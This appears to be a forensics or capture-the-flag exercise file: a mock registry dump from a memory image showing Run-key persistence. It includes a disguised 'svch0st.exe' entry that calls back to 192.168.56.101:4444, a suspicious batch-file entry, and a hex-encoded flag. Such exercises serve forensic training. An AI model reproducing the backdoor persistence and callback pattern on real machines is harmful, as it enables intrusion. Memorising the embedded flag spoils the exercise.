@@ -1,0 +1,35 @@
+Registry Hive Dump -- HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+Source: SOFTWARE hive extracted from memdump
+Tool: hivex / reglookup
+
+Key: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+LastWrite: 2024-11-13 03:39:02 UTC
+
+Values:
+  [1] Name    : WindowsDefenderUpdate
+      Type    : REG_SZ
+      Data    : "C:\WINDOWS\Temp\svch0st.exe -c 192.168.56.101 -p 4444 -k d4rk_c0mm4nd"
+
+  [2] Name    : Adobe Acrobat Update
+      Type    : REG_SZ
+      Data    : "C:\Program Files\Adobe\Acrobat\AcroRd32.exe /Update"
+
+  [3] Name    : QuickTime Task
+      Type    : REG_SZ
+      Data    : "C:\Program Files\QuickTime\qttask.exe -atboottime"
+
+---
+Key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+LastWrite: 2024-11-13 03:39:04 UTC
+
+Values:
+  [1] Name    : GhostUpdater
+      Type    : REG_SZ
+      Data    : "C:\Users\victim\AppData\Roaming\ghost_update.bat"
+
+---
+Suspicious Encoded Blob found at:
+HKCU\Software\Microsoft\Internet Explorer\Extensions\BlueKey
+  Type    : REG_BINARY
+  Hex     : 426c7565 52616e67 657b6d33 6d30 72795f 64306d70 5f347274 31663463 74355f72 33763334 6c5f346c 6c7d0a
+  NOTE    : Decode this value to obtain a key artifact.
